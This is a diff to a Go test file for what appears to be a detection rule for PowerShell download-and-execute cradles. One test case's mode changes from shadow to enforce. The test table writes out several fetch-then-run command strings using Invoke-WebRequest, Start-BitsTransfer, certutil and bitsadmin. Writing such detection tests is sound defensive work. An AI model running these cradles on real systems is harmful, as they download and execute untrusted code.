@@ -176,7 +176,7 @@ func TestPowerShellCradleSpellingsAreTheDownloadExecuteRule(t *testing.T) {
 		// Fetch to a file, then run that file (the file is a literal path).
 		{"download then run the file", `iwr ` + url + ` -OutFile p.ps1; .\p.ps1`, shadow},
 		{"download then call the file", `iwr ` + url + ` -OutFile C:\work\p.ps1; & C:\work\p.ps1`, shadow},
-		{"download then start the file", `Invoke-WebRequest -Uri ` + url + ` -OutFile C:\work\a.exe; Start-Process C:\work\a.exe`, shadow},
+		{"download then start the file", `Invoke-WebRequest -Uri ` + url + ` -OutFile C:\work\a.exe; Start-Process C:\work\a.exe`, enforce}, // a single ; reads like a line break (rel-1-0-10:GAP-0446)
 		{"bits transfer then run", `Start-BitsTransfer -Source ` + url + ` -Destination C:\work\a.exe; & C:\work\a.exe`, shadow},
 		{"certutil transfer then run", `certutil -urlcache -f ` + url + ` C:\work\a.exe; C:\work\a.exe`, shadow},
 		{"bitsadmin transfer then run", `bitsadmin /transfer j ` + url + ` C:\work\a.exe; Start-Process C:\work\a.exe`, shadow},
